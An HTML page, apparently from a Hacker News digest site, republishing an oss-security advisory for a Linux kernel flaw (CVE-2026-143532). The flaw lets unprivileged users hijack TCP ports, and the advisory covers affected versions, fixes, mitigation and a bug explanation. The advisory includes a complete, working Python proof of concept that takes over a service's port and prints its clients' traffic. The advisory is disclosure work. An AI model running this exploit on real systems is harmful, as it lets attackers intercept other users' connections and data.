@@ -1,0 +1,109 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Unprivileged users can hijack TCP ports on Linux kernels since 4.11 · HN Daily</title>
+  <meta name="description" content="Powered by blists - more mailing lists">
+  <meta name="color-scheme" content="light dark">
+  <link rel="canonical" href="https://espipj.github.io/hn-newspaper-site/story/2026-12-08/50800677.html">
+  <meta property="og:title" content="Unprivileged users can hijack TCP ports on Linux kernels since 4.11 · HN Daily">
+  <meta property="og:description" content="Powered by blists - more mailing lists">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://espipj.github.io/hn-newspaper-site/story/2026-12-08/50800677.html">
+  <meta property="og:site_name" content="HN Daily">
+  <meta name="twitter:card" content="summary">
+  <link rel="stylesheet" href="../../style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to article</a>
+<header class="masthead">
+  <p class="eyebrow"><a href="../../index.html">HN Daily</a> / <a href="../../archive/2026-12-08/index.html">Tue 8 Dec 2026</a></p>
+  <h1>Unprivileged users can hijack TCP ports on Linux kernels since 4.11</h1>
+  <p class="meta">openwall.com · 747 points · 167 comments · by acossta</p>
+  <nav aria-label="Story links">
+    <a href="../../archive/2026-12-08/index.html">Edition</a>
+    <a href="../../archive/index.html">Archive</a>
+    <a href="https://github.com/espipj/hn-newspaper-site/releases/tag/hn-daily-2026-12-08">EPUB</a>
+    <a href="https://www.openwall.com/lists/oss-security/2026/12/07/3" rel="noreferrer">Original</a>
+    <a href="https://news.ycombinator.com/item?id=50800677" rel="noreferrer">HN discussion</a>
+  </nav>
+</header>
+<main id="main">
+  <p class="lede">Powered by blists - more mailing lists</p>
+  
+  <article class="article-text">
+    <p>Products</p>
+<p>Openwall GNU/*/Linux server OS</p>
+<p>Linux Kernel Runtime Guard</p>
+<p>John the Ripper password cracker</p>
+<p>Free &amp; Open Source for any platform</p>
+<p>in the cloud</p>
+<p>Pro for Linux</p>
+<p>Pro for macOS</p>
+<p>Wordlists for password cracking</p>
+<p>passwdqc policy enforcement</p>
+<p>Free &amp; Open Source for Unix</p>
+<p>Pro for Windows (Active Directory)</p>
+<p>yescrypt KDF &amp; password hashing</p>
+<p>yespower Proof-of-Work (PoW)</p>
+<p>crypt_blowfish password hashing</p>
+<p>phpass ditto in PHP</p>
+<p>tcb better password shadowing</p>
+<p>Pluggable Authentication Modules</p>
+<p>scanlogd port scan detector</p>
+<p>popa3d tiny POP3 daemon</p>
+<p>blists web interface to mailing lists</p>
+<p>msulogin single user mode login</p>
+<p>php_mt_seed mt_rand() cracker</p>
+<p>Services</p>
+<p>Publications</p>
+<p>Articles</p>
+<p>Presentations</p>
+<p>Resources</p>
+<p>Mailing lists</p>
+<p>Community wiki</p>
+<p>Source code repositories (GitHub)</p>
+<p>File archive &amp; mirrors</p>
+<p>How to verify digital signatures</p>
+<p>OVE IDs</p>
+<p>What&#39;s new</p>
+<p>[&lt;prev] [next&gt;] [thread-next&gt;] [day] [month] [year] [list]</p>
+<p>Message-ID: &lt;20261207201113.10424-1-juanagusnicco@gmail.com&gt; Date: Mon, 7 Dec 2026 15:11:13 -0500 From: Juan Agustin Niccolini &lt;juanagusnicco@...il.com&gt; To: oss-security@...ts.openwall.com Subject: CVE-2026-143532: Linux TCP port hijack by unprivileged users (4.11 to 7.4-rc3, any configuration)</p>
+<p>Hello everyone,</p>
+<p>I am writing to inform you about CVE-2026-143532, a vulnerability in the Linux kernel TCP implementation that allows unprivileged users to hijack ports belonging to other users. The flaw was introduced in v4.11 (2017) by a performance optimization that skipped conflict checks under certain circumstances; the fix keeps the optimization and is available on all supported stable releases. A deterministic proof of concept of the attack is available below. All unpatched kernels are affected no matter the configuration they use.</p>
+<p>Impact ------ An unprivileged user, process, or sandboxed app can hijack a port in use by another process and get all of its traffic. No special configuration is needed to be vulnerable. Ports using TCP and listening on 0.0.0.0 are affected.</p>
+<p>CVSS: 7.8 High - CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H Source: kernel CNA - https://git.kernel.org/pub/scm/linux/security/vulns.git/tree/cve/published/2026/CVE-2026-143532.cvss</p>
+<p>Affected versions ----------------- Introduced in: v4.11 (2017-04-30) with commit 637bc8bbe6c0a288a596edfdcdd5657c72a848db Fixed in: v7.4-rc4 (2026-11-22) with commit f675070191f202010b010160b509a543dd232ae6 The fix is available in the following stable releases: 6.1.194, 6.6.164, 6.12.121, 6.18.67, and 7.3.8</p>
+<p>Source: kernel CNA - https://lore.kernel.org/linux-cve-announce/2026120708-CVE-2026-143532-876d@gregkh/</p>
+<p>Mitigation ---------- There is no general mitigation for this issue that can be applied without side effects. Restricting unprivileged port binding or limiting which ports each service may bind can prevent exploitation, but it requires configuration specific to each system and may affect existing services. Updating the kernel is the recommended fix.</p>
+<p>Bug summary ----------- When a program binds a TCP port, the kernel checks the new socket against every socket already using that port and refuses it if they would conflict. To make this faster, the kernel remembers one socket on the port that already passed the check, and lets later SO_REUSEPORT sockets that resemble it skip the check entirely. That shortcut ignores two socket options that decide whether sockets conflict: binding to a network interface (SO_BINDTODEVICE) and IPv6-only mode (IPV6_V6ONLY).</p>
+<p>An attacker first binds a socket that does not conflict with the victim, for example an IPv6-only socket on the same port as a service listening on 0.0.0.0. The kernel accepts it and remembers it. The attacker then binds a second socket that does conflict with the victim, and the kernel accepts it without checking because it resembles the first one. The attacker is now listening on the victim&#39;s address and port. By also setting options that make its socket a better match for incoming connections (SO_BINDTODEVICE and SO_INCOMING_CPU), it receives all the victim&#39;s new connections.</p>
+<p>Proof of Concept ---------------- The script below takes over a TCP service listening on 0.0.0.0 and prints what its clients send to it. It needs no privileges, and the service it steals from keeps running: it is never stopped, restarted, or sent an error. On a fixed kernel the script exits reporting that the bind was refused.</p>
+<p>#!/usr/bin/env python3 # SPDX-License-Identifier: MIT # Copyright (c) 2026 Juan Agustin Niccolini &lt;juanagusnicco@...il.com&gt; # # CVE-2026-143532 proof of concept: take over another user&#39;s TCP service # listening on 0.0.0.0 and print what its clients send. # # Set TARGET_PORT to the port of the service to take over, then: # # python3 poc.py # # Needs no privileges. The service keeps running and is never restarted. import errno, os, select, socket, sys</p>
+<p>TARGET_PORT = 3306</p>
+<p>SO_INCOMING_CPU = 49</p>
+<p># 1. Bind a socket that does not conflict with the victim: IPv6-only, # so it shares no address with a service on 0.0.0.0. The kernel # checks it, admits it, and remembers it as the port&#39;s cached socket. seed = socket.socket(socket.AF_INET6, socket.SOCK_STREAM) seed.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 1) seed.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1) try: seed.bind((&quot;::&quot;, TARGET_PORT)) except OSError as e: if e.errno == errno.EACCES: sys.exit(f&quot;port {TARGET_PORT} is a privileged port, which this &quot; f&quot;does not reach&quot;) sys.exit(f&quot;the seed bind was refused ({e.strerror}): the service on &quot; f&quot;port {TARGET_PORT} listens on IPv6 as well, so it does not &quot; f&quot;have the shape this attack needs&quot;)</p>
+<p># 2. Sockets that do conflict: dual-stack, so they cover the victim&#39;s # 0.0.0.0. The kernel admits them without any check because they resemble # the seed. One per interface and CPU: being bound to the interface a # connection arrives on, and to the CPU that handles it, makes them a # better match for it than the victim&#39;s socket. listeners = [] for _, ifname in socket.if_nameindex(): for cpu in range(os.cpu_count()): s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM) s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 0) s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1) s.setsockopt(socket.SOL_SOCKET, socket.SO_BINDTODEVICE, ifname.encode()) s.setsockopt(socket.SOL_SOCKET, SO_INCOMING_CPU, cpu) try: s.bind((&quot;::&quot;, TARGET_PORT)) s.listen(128) except OSError as e: sys.exit(f&quot;bind refused ({e.strerror}): this kernel is fixed&quot;) listeners.append(s) print(f&quot;listening on port {TARGET_PORT} as uid {os.getuid()} with &quot; f&quot;{len(listeners)} sockets&quot;, flush=True)</p>
+<p># 3. Print the hijacked traffic. while True: for s in select.select(listeners, [], [])[0]: conn, peer = s.accept() conn.settimeout(2) try: data = conn.recv(4096) except OSError: data = b&quot;&quot; print(f&quot;from {peer[0]}:{peer[1]}: {data!r}&quot;, flush=True) conn.close()</p>
+<p>Timeline and credit ------------------- 2026-11-06 Bug found 2026-11-11 Fix posted publicly to netdev 2026-11-16 Fix applied to net.git 2026-11-22 Fix released in v7.4-rc4 2026-12-06 Fix released in 6.1.194, 6.6.164, 6.12.121, 6.18.67 and 7.3.8 2026-12-07 CVE-2026-143532 assigned</p>
+<p>Found and fixed by Juan Agustin Niccolini. Thanks to Eric Dumazet and Kuniyuki Iwashima for reviewing the fix.</p>
+<p>References ---------- A technical writeup is available here: https://agus.red/writeups/tcp-port-hijack/</p>
+<p>The fix is available here: https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=f675070191f202010b010160b509a543dd232ae6</p>
+<p>I am happy to answer any questions. You may reply to this email or email in private if preferred.</p>
+<p>Best, Juan Agustin Niccolini juanagusnicco@...il.com https://agus.red</p>
+<p>Powered by blists - more mailing lists</p>
+<p>Please check out the</p>
+<p>Open Source Software Security Wiki, which is counterpart to this mailing list.</p>
+<p>Confused about mailing lists and their use? Read about mailing lists on Wikipedia and check out these guidelines on proper formatting of your messages.</p>
+  </article>
+  <p class="source-link"><a href="https://www.openwall.com/lists/oss-security/2026/12/07/3" rel="noreferrer">Continue reading at openwall.com →</a></p>
+  <p class="permalink">Permalink: <a href="https://espipj.github.io/hn-newspaper-site/story/2026-12-08/50800677.html">https://espipj.github.io/hn-newspaper-site/story/2026-12-08/50800677.html</a></p>
+</main>
+<footer>
+  <p><strong>EPUB:</strong> <a href="https://github.com/espipj/hn-newspaper-site/releases/tag/hn-daily-2026-12-08">Download the 2026-12-08 edition from GitHub Releases</a></p>
+  <p><a href="../../index.html">Today</a> · <a href="../../archive/index.html">All editions</a> · <a href="https://github.com/espipj/hn-newspaper">Source</a> · <a href="https://news.ycombinator.com">Hacker News</a></p>
+  <p class="small">Generated 8 Dec 2026, 20:13 UTC. No JavaScript, cookies or tracking.</p>
+</footer>
+</body>
+</html>
